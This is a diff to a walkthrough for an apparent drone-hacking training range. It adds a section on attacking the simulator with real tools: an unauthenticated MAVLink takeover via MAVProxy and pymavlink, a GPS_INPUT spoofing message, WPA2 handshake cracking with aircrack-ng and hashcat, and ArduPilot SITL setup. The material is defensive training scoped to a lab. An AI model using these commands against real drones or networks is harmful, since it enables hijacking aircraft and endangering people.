@@ -1,7 +1,8 @@
 # Rogue Rotor Walkthrough
 
 A complete guide: setup, the big screen, the attack terminal, all 8
-challenges, the free world, and fixes for common problems.
+challenges, the free world, attacking with real tools, and fixes for common
+problems.
 
 > **Spoilers.** This page contains every solution. If you want to solve the
 > challenges yourself, read parts 1 to 3, then use `hint` in the terminal.
@@ -14,8 +15,9 @@ real drone, and real tools such as `aircrack-ng` have no effect on it.
 - [3. The attack terminal](#3-the-attack-terminal)
 - [4. The 8 challenges](#4-the-8-challenges)
 - [5. The free world](#5-the-free-world)
-- [6. Running a class or demo](#6-running-a-class-or-demo)
-- [7. Troubleshooting](#7-troubleshooting)
+- [6. Attacking with real tools](#6-attacking-with-real-tools)
+- [7. Running a class or demo](#7-running-a-class-or-demo)
+- [8. Troubleshooting](#8-troubleshooting)
 
 ---
 
@@ -472,7 +474,116 @@ python3 rotor.py < attack.txt
 
 ---
 
-## 6. Running a class or demo
+## 6. Attacking with real tools
+
+The free world is not only driven by the built-in console. It is a **real
+MAVLink endpoint**, and it serves a **real WPA2 handshake**. You can put the
+console away and use the same tools you would against real hardware. Only the
+target is simulated, and nothing is transmitted over the air.
+
+> **The line.** Everything here attacks the simulator over the network
+> (localhost or the server's IP). The range never transmits: no over-the-air
+> WiFi deauth, no GPS radio spoofing, nothing aimed at a network or device you
+> do not own. Real radios against the real world are illegal and dangerous and
+> are deliberately out of scope.
+
+### 6.1 Fly it with MAVProxy / pymavlink / QGroundControl
+
+The drone speaks MAVLink on **TCP 5760** and **UDP 14550** with no
+authentication — that is the vulnerability, and it is why message signing
+exists.
+
+```bash
+pip install MAVProxy            # if you do not have it
+mavproxy.py --master=tcp:HOST:5760
+```
+
+At the `MAV>` prompt, this is a complete unauthenticated takeover:
+
+```text
+arm throttle
+mode guided
+takeoff 20
+```
+
+Watch the big screen: the drone arms and climbs, and the HUD flips to
+`ATTACKER IN CONTROL`. QGroundControl works too — add a Comm Link of type TCP
+to `HOST:5760`, or let it find the UDP stream on 14550.
+
+A tiny `pymavlink` script does the same, which is the basis of a real
+MAVLink exploit:
+
+```python
+from pymavlink import mavutil
+m = mavutil.mavlink_connection("tcp:HOST:5760")
+m.wait_heartbeat()
+m.arducopter_arm()
+m.set_mode("GUIDED")
+m.mav.command_long_send(m.target_system, m.target_component,
+    mavutil.mavlink.MAV_CMD_NAV_TAKEOFF, 0, 0,0,0,0, 0,0, 25)
+```
+
+### 6.2 Spoof GPS with a real message
+
+Send a `GPS_INPUT` message and the autopilot trusts it with no plausibility
+check — a software GPS-spoofing feed, no radio involved:
+
+```python
+m.mav.gps_input_send(0,0,0,0,0, 3, int(37.6250*1e7), int(-122.3800*1e7), 30,
+                     1,1, 0,0,0, 0,0,0, 12)
+```
+
+The believed position jumps on the map and the autopilot steers to "correct"
+a position error that is not real.
+
+### 6.3 Crack a real WiFi handshake
+
+The range serves a genuine WPA2 four-way handshake. Recover its passphrase
+offline with the real tools — this is maths over a file, not a transmission.
+
+```bash
+curl -s http://HOST:5000/range/DroneNet_7301.cap -o hs.cap
+curl -s http://HOST:5000/range/wordlist.txt -o words.txt
+aircrack-ng -w words.txt hs.cap
+```
+
+aircrack-ng prints `KEY FOUND! [ flyhigh1 ]`. That passphrase is the drone's
+own, so you can walk straight from the real crack into taking the link:
+
+```text
+use world
+wifi connect --ssid DroneNet_7301 --psk flyhigh1
+```
+
+Prefer hashcat? Convert with `hcxpcapngtool hs.cap -o hs.22000` and run
+`hashcat -m 22000 hs.22000 words.txt`. (Your own longer wordlist works too;
+the password is a common one.)
+
+### 6.4 Real ArduPilot (SITL mode)
+
+For the most authentic target, the range can run a genuine **ArduPilot SITL**
+autopilot behind the same ports, so your tools fly the real flight code —
+real prearm checks, real EKF, real failsafes.
+
+```bash
+# in docker-compose.yml: set WITH_SITL=1 (build arg) and ROTOR_SITL=launch
+docker compose up --build
+# or without Docker:
+pip install -r requirements-sitl.txt
+ROTOR_SITL=launch python3 app.py
+```
+
+Then attack `tcp:HOST:5760` with MAVProxy exactly as in 6.1. Because it is a
+real autopilot, you will meet real behaviour: it may refuse to arm until the
+EKF is ready, and modes behave as ArduCopter actually does. To point the range
+at a SITL you are already running, set `ROTOR_SITL=tcp:127.0.0.1:5760` instead
+of `launch`. Run `python3 sitlbridge.py` on its own to launch SITL and proxy
+it without the web app.
+
+The non-MAVLink attacks (WiFi, firmware, telemetry replay) stay in the default
+range; SITL mode is specifically the MAVLink/flight autopilot.
+
+## 7. Running a class or demo
 
 **Setup.** Put `/screen` on the projector. Attackers connect with the
 server's IP address. Several people can attack the same drone at once, and
@@ -497,7 +608,7 @@ simulated drone, so run it only on a network you trust.
 
 ---
 
-## 7. Troubleshooting
+## 8. Troubleshooting
 
 | Problem | Fix |
 |---|---|
@@ -510,6 +621,9 @@ simulated drone, so run it only on a network you trust.
 | `No command link` | Run `connect mavlink` first |
 | `Unrecognized command` | It may belong to another target. `help` shows what this one has |
 | `The aircraft is wreckage` | `recover`, or reset on the big screen |
+| `mavproxy.py: command not found` | `pip install MAVProxy` (it is separate from pymavlink) |
+| MAVProxy / QGC will not connect | Check the app log shows the MAVLink endpoint, and that ports 5760/14550 are published (Docker) and open in the firewall |
+| SITL will not arm | Real prearm checks. Wait for the EKF, then `arm throttle` in MAVProxy; the range relaxes `ARMING_CHECK` in launch mode |
 | "3D too slow here" or "3D unavailable" on the dashboard | Turn on hardware acceleration in the browser, or choose VIEW: low |
 | No sound | Press **start full screen** once; browsers block sound before a click. Then check `M` |
 
